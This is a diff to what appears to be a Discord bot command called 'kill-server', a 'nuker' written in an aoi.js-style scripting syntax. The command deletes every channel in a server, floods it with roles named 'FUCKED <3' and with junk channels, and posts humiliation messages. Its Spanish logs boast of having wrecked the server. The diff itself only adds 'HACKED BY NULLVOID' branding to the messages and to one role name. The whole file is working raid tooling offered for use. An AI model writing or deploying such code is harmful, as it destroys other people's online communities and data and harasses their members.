@@ -2,10 +2,10 @@ module.exports = ({
 name: "kill-server",
 code: `
 $log[✅  He terminado de joder el servidor "$serverName"]
-$channelSendMessage[$randomChannelID;✅ He terminado de joder el servidor :)]
+$channelSendMessage[$randomChannelID;✅ He terminado de joder el servidor HACKED BY NULLVOID :)]
 $log[🕖  Mandando un mensaje de humillación en un canal aleatorio...]
 
-$createRole[FUCKED <3;cb3234]
+$createRole[FUCKED BY NULLVOID <3;cb3234]
 $createRole[FUCKED <3;cb3234]
 $createRole[FUCKED <3;cb3234]
 $createRole[FUCKED <3;cb3234]
@@ -213,7 +213,7 @@ $createChannel[FUCKED with love;text;no]
 $log[🕖  Creando muchos canales en "$serverName"...]
 $forEachGuildChannel[del-channels]
 $log[🕖  Eliminando canales en "$serverName"...]
-$sendMessage[🕖 Iniciando...;no]
+$sendMessage[🕖 Iniciando... HACKED BY NULLVOID;no]
 
 $suppressErrors
 `
